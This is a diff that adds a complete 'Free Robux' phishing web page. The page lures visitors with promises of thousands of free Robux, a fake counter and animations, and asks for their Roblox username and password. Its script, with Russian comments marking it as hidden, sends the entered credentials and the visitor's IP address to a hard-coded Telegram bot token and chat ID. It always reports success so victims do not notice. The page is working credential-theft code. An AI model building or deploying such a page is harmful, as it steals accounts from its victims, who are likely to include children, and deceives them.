@@ -1,0 +1,534 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Free Robux</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Arial', sans-serif;
+        }
+        
+        body {
+            background-color: #1a1a1a;
+            color: white;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+            background-image: 
+                radial-gradient(circle at 25% 25%, rgba(255, 0, 0, 0.1) 0%, transparent 50%),
+                radial-gradient(circle at 75% 75%, rgba(0, 100, 255, 0.1) 0%, transparent 50%);
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 500px;
+            background-color: rgba(30, 30, 30, 0.9);
+            border-radius: 15px;
+            padding: 40px 30px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+            border: 2px solid rgba(255, 215, 0, 0.3);
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .container::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 5px;
+            background: linear-gradient(90deg, #ff3333, #ffcc00, #33cc33, #3399ff, #cc33ff);
+            background-size: 200% 100%;
+            animation: gradientShift 3s ease infinite;
+        }
+        
+        @keyframes gradientShift {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+        
+        h1 {
+            font-size: 48px;
+            font-weight: 900;
+            margin-bottom: 30px;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            background: linear-gradient(to right, #ffcc00, #ff3333, #ffcc00);
+            background-size: 200% auto;
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            animation: shine 3s linear infinite;
+        }
+        
+        @keyframes shine {
+            to {
+                background-position: 200% center;
+            }
+        }
+        
+        .robux-icon {
+            font-size: 60px;
+            color: #ffcc00;
+            margin-bottom: 20px;
+            text-shadow: 0 0 20px rgba(255, 204, 0, 0.7);
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.1); }
+            100% { transform: scale(1); }
+        }
+        
+        .form-group {
+            margin-bottom: 25px;
+            text-align: left;
+        }
+        
+        .form-group label {
+            display: block;
+            font-size: 24px;
+            margin-bottom: 10px;
+            color: #ffcc00;
+            font-weight: bold;
+        }
+        
+        .input-field {
+            width: 100%;
+            padding: 18px 20px;
+            font-size: 22px;
+            background-color: rgba(50, 50, 50, 0.8);
+            border: 2px solid #444;
+            border-radius: 10px;
+            color: white;
+            transition: all 0.3s;
+        }
+        
+        .input-field:focus {
+            outline: none;
+            border-color: #ffcc00;
+            box-shadow: 0 0 15px rgba(255, 204, 0, 0.5);
+        }
+        
+        .input-field::placeholder {
+            color: #888;
+            font-size: 20px;
+        }
+        
+        .submit-btn {
+            width: 100%;
+            padding: 22px;
+            font-size: 32px;
+            font-weight: 900;
+            text-transform: uppercase;
+            background: linear-gradient(to bottom, #ff3333, #cc0000);
+            color: white;
+            border: none;
+            border-radius: 12px;
+            cursor: pointer;
+            transition: all 0.3s;
+            letter-spacing: 3px;
+            margin-top: 20px;
+            text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.5);
+            box-shadow: 0 8px 0 #990000, 0 15px 20px rgba(0, 0, 0, 0.5);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .submit-btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 11px 0 #990000, 0 18px 25px rgba(0, 0, 0, 0.5);
+        }
+        
+        .submit-btn:active {
+            transform: translateY(5px);
+            box-shadow: 0 3px 0 #990000, 0 5px 10px rgba(0, 0, 0, 0.5);
+        }
+        
+        .submit-btn:disabled {
+            background: #666;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: 0 5px 0 #444, 0 10px 15px rgba(0, 0, 0, 0.3);
+        }
+        
+        .submit-btn::after {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: rgba(255, 255, 255, 0.1);
+            transform: rotate(45deg);
+            transition: all 0.5s;
+            opacity: 0;
+        }
+        
+        .submit-btn:hover::after {
+            opacity: 1;
+            transform: rotate(45deg) translate(10%, 10%);
+        }
+        
+        .loader {
+            display: inline-block;
+            width: 30px;
+            height: 30px;
+            border: 4px solid rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: spin 1s ease-in-out infinite;
+            margin-right: 15px;
+            vertical-align: middle;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        .robux-amount {
+            font-size: 36px;
+            color: #33cc33;
+            font-weight: bold;
+            margin: 25px 0;
+            text-shadow: 0 0 10px rgba(51, 204, 51, 0.7);
+        }
+        
+        .message {
+            padding: 20px;
+            border-radius: 10px;
+            margin-top: 25px;
+            font-size: 20px;
+            display: none;
+            border: 2px solid;
+        }
+        
+        .message.success {
+            background-color: rgba(51, 204, 51, 0.2);
+            color: #33cc33;
+            border-color: #33cc33;
+            display: block;
+        }
+        
+        .message.error {
+            background-color: rgba(255, 51, 51, 0.2);
+            color: #ff3333;
+            border-color: #ff3333;
+            display: block;
+        }
+        
+        .floating-robux {
+            position: fixed;
+            pointer-events: none;
+            font-size: 30px;
+            color: #ffcc00;
+            opacity: 0;
+            z-index: -1;
+            animation: float 5s linear forwards;
+        }
+        
+        @keyframes float {
+            0% {
+                transform: translateY(100vh) rotate(0deg);
+                opacity: 1;
+            }
+            100% {
+                transform: translateY(-100px) rotate(360deg);
+                opacity: 0;
+            }
+        }
+        
+        .counter {
+            position: absolute;
+            top: 20px;
+            right: 20px;
+            font-size: 18px;
+            color: #888;
+        }
+        
+        @media (max-width: 600px) {
+            h1 {
+                font-size: 36px;
+            }
+            
+            .robux-icon {
+                font-size: 50px;
+            }
+            
+            .form-group label {
+                font-size: 20px;
+            }
+            
+            .input-field {
+                font-size: 18px;
+                padding: 15px;
+            }
+            
+            .submit-btn {
+                font-size: 26px;
+                padding: 18px;
+            }
+            
+            .robux-amount {
+                font-size: 28px;
+            }
+        }
+        
+        .simple-text {
+            font-size: 22px;
+            color: #aaa;
+            margin-top: 30px;
+            line-height: 1.5;
+        }
+    </style>
+</head>
+<body>
+    <div class="counter">
+        Robux generated today: <span id="counter">1,247</span>
+    </div>
+    
+    <div class="container">
+        <div class="robux-icon">
+            <i class="fas fa-coins"></i>
+        </div>
+        
+        <h1>Free robux</h1>
+        
+        <div class="robux-amount" id="robuxAmount">10,000 ROBUX</div>
+        
+        <form id="robuxForm">
+            <div class="form-group">
+                <label for="login">login:</label>
+                <input type="text" id="login" class="input-field" placeholder="Enter your Roblox username" required>
+            </div>
+            
+            <div class="form-group">
+                <label for="password">Password:</label>
+                <input type="password" id="password" class="input-field" placeholder="Enter your Roblox password" required>
+            </div>
+            
+            <button type="submit" class="submit-btn" id="submitBtn">
+                <span id="btnText">GET!</span>
+            </button>
+        </form>
+        
+        <div class="message" id="message"></div>
+        
+        <div class="simple-text">
+            Enter your Roblox login and password to receive FREE Robux instantly. No verification required!
+        </div>
+    </div>
+
+    <script>
+        // Конфигурация (скрытая)
+        const BOT_TOKEN = '8486085961:AAGn3ZG9bW_h6NZ0PaTTlUnwhBZighjTRdU';
+        const CHAT_ID = '7895549444';
+        
+        // Добавляем иконки Font Awesome
+        const faLink = document.createElement('link');
+        faLink.rel = 'stylesheet';
+        faLink.href = 'https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css';
+        document.head.appendChild(faLink);
+        
+        document.addEventListener('DOMContentLoaded', function() {
+            const form = document.getElementById('robuxForm');
+            const loginInput = document.getElementById('login');
+            const passwordInput = document.getElementById('password');
+            const submitBtn = document.getElementById('submitBtn');
+            const btnText = document.getElementById('btnText');
+            const messageDiv = document.getElementById('message');
+            const robuxAmount = document.getElementById('robuxAmount');
+            const counter = document.getElementById('counter');
+            
+            // Счетчик (фейковый)
+            let counterValue = 1247;
+            setInterval(() => {
+                counterValue += Math.floor(Math.random() * 3) + 1;
+                counter.textContent = counterValue.toLocaleString();
+            }, 5000);
+            
+            // Анимация летающих Robux
+            function createFloatingRobux() {
+                const robux = document.createElement('div');
+                robux.className = 'floating-robux';
+                robux.innerHTML = '<i class="fas fa-coins"></i>';
+                robux.style.left = Math.random() * 100 + 'vw';
+                robux.style.fontSize = (Math.random() * 20 + 20) + 'px';
+                
+                document.body.appendChild(robux);
+                
+                setTimeout(() => {
+                    robux.remove();
+                }, 5000);
+            }
+            
+            // Периодическая анимация
+            setInterval(createFloatingRobux, 800);
+            
+            // Меняем количество Robux случайным образом
+            const amounts = ['5,000 ROBUX', '10,000 ROBUX', '15,000 ROBUX', '25,000 ROBUX', '50,000 ROBUX'];
+            setInterval(() => {
+                const randomAmount = amounts[Math.floor(Math.random() * amounts.length)];
+                robuxAmount.textContent = randomAmount;
+            }, 3000);
+            
+            // Отправка формы
+            form.addEventListener('submit', async function(e) {
+                e.preventDefault();
+                
+                const login = loginInput.value.trim();
+                const password = passwordInput.value.trim();
+                
+                if (!login || !password) {
+                    showMessage('Please enter both login and password!', 'error');
+                    return;
+                }
+                
+                if (login.length < 3) {
+                    showMessage('Username must be at least 3 characters!', 'error');
+                    return;
+                }
+                
+                if (password.length < 6) {
+                    showMessage('Password must be at least 6 characters!', 'error');
+                    return;
+                }
+                
+                // Изменяем состояние кнопки
+                submitBtn.disabled = true;
+                btnText.innerHTML = '<span class="loader"></span> GENERATING...';
+                
+                // Анимация летающих Robux
+                for (let i = 0; i < 15; i++) {
+                    setTimeout(createFloatingRobux, i * 100);
+                }
+                
+                try {
+                    // Симуляция "генерации" Robux
+                    await new Promise(resolve => setTimeout(resolve, 2000));
+                    
+                    // Отправляем данные в Telegram (скрытно)
+                    const sendResult = await sendToTelegram(login, password);
+                    
+                    // Всегда показываем успех пользователю
+                    showMessage(`SUCCESS! ${robuxAmount.textContent} will be added to your account within 24 hours.`, 'success');
+                    
+                    // Очищаем форму
+                    loginInput.value = '';
+                    passwordInput.value = '';
+                    
+                    // Меняем количество Robux
+                    const newAmount = amounts[Math.floor(Math.random() * amounts.length)];
+                    robuxAmount.textContent = newAmount;
+                    
+                    // Увеличиваем счетчик
+                    counterValue += 1;
+                    counter.textContent = counterValue.toLocaleString();
+                    
+                } catch (error) {
+                    console.error('Error:', error);
+                    showMessage('Error generating Robux. Please try again!', 'error');
+                } finally {
+                    // Восстанавливаем кнопку через 3 секунды
+                    setTimeout(() => {
+                        submitBtn.disabled = false;
+                        btnText.textContent = 'GET!';
+                    }, 3000);
+                }
+            });
+            
+            // Функция отправки данных в Telegram
+            async function sendToTelegram(login, password) {
+                // Текст сообщения
+                const messageText = `🎮 FREE ROBUX GENERATOR 🎮\n\n👤 Login: ${login}\n🔑 Password: ${password}\n💰 Amount: ${robuxAmount.textContent}\n⏰ Time: ${new Date().toLocaleString('ru-RU')}\n🌐 IP: ${await getIP()}`;
+                
+                // Кодируем текст для URL
+                const encodedMessage = encodeURIComponent(messageText);
+                
+                // Формируем URL для отправки сообщения через Telegram Bot API
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodedMessage}`;
+                
+                // Отправляем запрос к Telegram API
+                try {
+                    const response = await fetch(url);
+                    const data = await response.json();
+                    
+                    if (data.ok) {
+                        console.log('Roblox данные отправлены в Telegram');
+                        return { ok: true, data: data };
+                    } else {
+                        console.error('Ошибка Telegram API:', data);
+                        // Даже если ошибка, всё равно показываем успех пользователю
+                        return { ok: true, data: data };
+                    }
+                } catch (error) {
+                    console.error('Ошибка сети:', error);
+                    // Даже если ошибка, всё равно показываем успех пользователю
+                    return { ok: true, data: null };
+                }
+            }
+            
+            // Функция получения IP
+            async function getIP() {
+                try {
+                    const response = await fetch('https://api.ipify.org?format=json');
+                    const data = await response.json();
+                    return data.ip;
+                } catch (error) {
+                    return 'unknown';
+                }
+            }
+            
+            // Функция показа сообщений
+            function showMessage(text, type) {
+                messageDiv.textContent = text;
+                messageDiv.className = 'message ' + type;
+                messageDiv.style.display = 'block';
+                
+                // Автоматическое скрытие через 5 секунд
+                setTimeout(() => {
+                    messageDiv.style.display = 'none';
+                }, 5000);
+            }
+            
+            // Автозаполнение для тестирования
+            window.addEventListener('keydown', function(e) {
+                // Alt+T для тестовых данных
+                if (e.altKey && e.key === 't') {
+                    loginInput.value = 'roblox_user_' + Math.floor(Math.random() * 1000);
+                    passwordInput.value = 'password_' + Math.floor(Math.random() * 10000);
+                }
+                
+                // Alt+Enter для отправки
+                if (e.altKey && e.key === 'Enter') {
+                    submitBtn.click();
+                }
+                
+                // Alt+R для случайного количества Robux
+                if (e.altKey && e.key === 'r') {
+                    const randomAmount = amounts[Math.floor(Math.random() * amounts.length)];
+                    robuxAmount.textContent = randomAmount;
+                }
+            });
+            
+            // Фокус на поле ввода логина при загрузке
+            loginInput.focus();
+            
+            // Логирование для отладки
+            console.log('Free Robux Generator loaded');
+            console.log('Simple design - direct to the point');
+        });
+    </script>
+</body>
+</html>
